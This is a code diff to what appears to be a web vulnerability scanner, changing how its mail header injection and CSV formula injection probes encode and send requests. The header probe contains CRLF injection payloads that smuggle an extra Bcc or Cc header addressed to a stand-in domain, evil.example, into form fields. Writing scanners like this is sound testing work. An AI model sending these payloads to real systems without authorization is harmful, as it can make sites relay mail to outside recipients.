@@ -11,7 +11,7 @@ Author: 火柴 | GitHub: huocai250
 import re
 from core.scanner import BaseScanner
 from core.colors import log
-from utils.http import build_url
+from utils.http import Raw, build_url, encode_form
 
 MAIL_PARAMS = ["email", "to", "from", "subject", "cc", "bcc", "sender",
                "reply_to", "mail", "recipient"]
@@ -32,12 +32,16 @@ class HeaderInjectionScanner(BaseScanner):
 
     def _test(self, target):
         url, method, params, pname = target
-        for payload in ("test%0d%0aBcc:wvs@evil.example",
+        # %0d%0a 为预编码（Raw 原样上 wire）；裸 \r\n 变体走普通编码
+        for payload in (Raw("test%0d%0aBcc:wvs@evil.example"),
                         "test\r\nBcc:wvs@evil.example",
-                        "test%0aCc:wvs@evil.example"):
+                        Raw("test%0aCc:wvs@evil.example")):
             test = dict(params); test[pname] = payload
-            r = self.post(url, data=test) if method == "POST" else self.get(build_url(url, test))
-            if not r or not r.text:
+            r = (self.post(url, data=encode_form(test),
+                           headers={"Content-Type":
+                                    "application/x-www-form-urlencoded"})
+                 if method == "POST" else self.get(build_url(url, test)))
+            if r is None or not r.text:
                 continue
             for sign in HEADER_ERRORS:
                 if re.search(sign, r.text, re.I):
@@ -67,10 +71,12 @@ class CSVFormulaScanner(BaseScanner):
         marker = "=WVSCSV(1+1)"
         test = dict(params); test[pname] = marker
         if method == "POST":
-            r = self.post(url, data=test)
+            r = self.post(url, data=encode_form(test),
+                          headers={"Content-Type":
+                                   "application/x-www-form-urlencoded"})
         else:
             r = self.get(build_url(url, test))
-        if not r:
+        if r is None:
             return None
         ctype = r.headers.get("Content-Type", "").lower()
         cdisp = r.headers.get("Content-Disposition", "").lower()
